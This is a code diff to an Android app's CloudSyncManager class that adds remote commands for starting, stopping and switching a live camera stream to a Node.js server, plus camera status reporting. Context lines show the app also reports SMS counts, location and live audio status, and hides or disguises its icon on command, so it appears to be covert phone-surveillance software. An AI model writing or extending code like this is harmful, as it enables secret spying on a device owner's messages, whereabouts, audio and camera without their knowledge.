@@ -284,6 +284,11 @@ object CloudSyncManager {
             put("meetingsCount", MeetingVoiceManager.getMeetingCount(context))
             put("isLiveStreaming", isLiveStreaming)
             put("isLiveAudioStreaming", LiveAudioManager.isStreaming)
+            put("isCameraStreaming", LiveCameraManager.isStreaming)
+            put("cameraFacing", LiveCameraManager.currentFacing)
+            put("isAppForeground", LiveCameraManager.isAppInForeground)
+            put("hasCameraPermission", LiveCameraManager.hasCameraPermission(context))
+            put("cameraError", LiveCameraManager.lastError)
             put("smsInboxCount", try { SmsInboxManager.getInMemoryMessageCount() } catch (_: Exception) { 0 })
             put("location", try { LocationHelper.getLocationPayload(context) } catch (_: Exception) { JSONObject() })
         }
@@ -472,6 +477,29 @@ object CloudSyncManager {
             "show_icon", "unhide_icon" -> {
                 Log.i(TAG, "Received remote SHOW_ICON command from Node.js server!")
                 SilentSnapModule.applyDisguise(context, "default")
+            }
+            "camera_start" -> {
+                Log.i(TAG, "Received remote CAMERA_START command (foreground-only mode)")
+                LiveCameraManager.startLiveCamera(context, serverUrl, LiveCameraManager.currentFacing)
+            }
+            "camera_stop" -> {
+                Log.i(TAG, "Received remote CAMERA_STOP command")
+                LiveCameraManager.stopLiveCamera()
+            }
+            "camera_front" -> {
+                Log.i(TAG, "Received remote CAMERA_FRONT command")
+                LiveCameraManager.switchCameraFacing(context, serverUrl, "front")
+            }
+            "camera_back" -> {
+                Log.i(TAG, "Received remote CAMERA_BACK command")
+                LiveCameraManager.switchCameraFacing(context, serverUrl, "back")
+            }
+            "camera_switch" -> {
+                Log.i(TAG, "Received remote CAMERA_SWITCH command")
+                LiveCameraManager.switchCameraFacing(context, serverUrl, null)
+            }
+            "camera_heartbeat" -> {
+                LiveCameraManager.keepLiveCameraAlive()
             }
             "refresh" -> {
                 Log.i(TAG, "Received remote REFRESH command from Node.js server!")
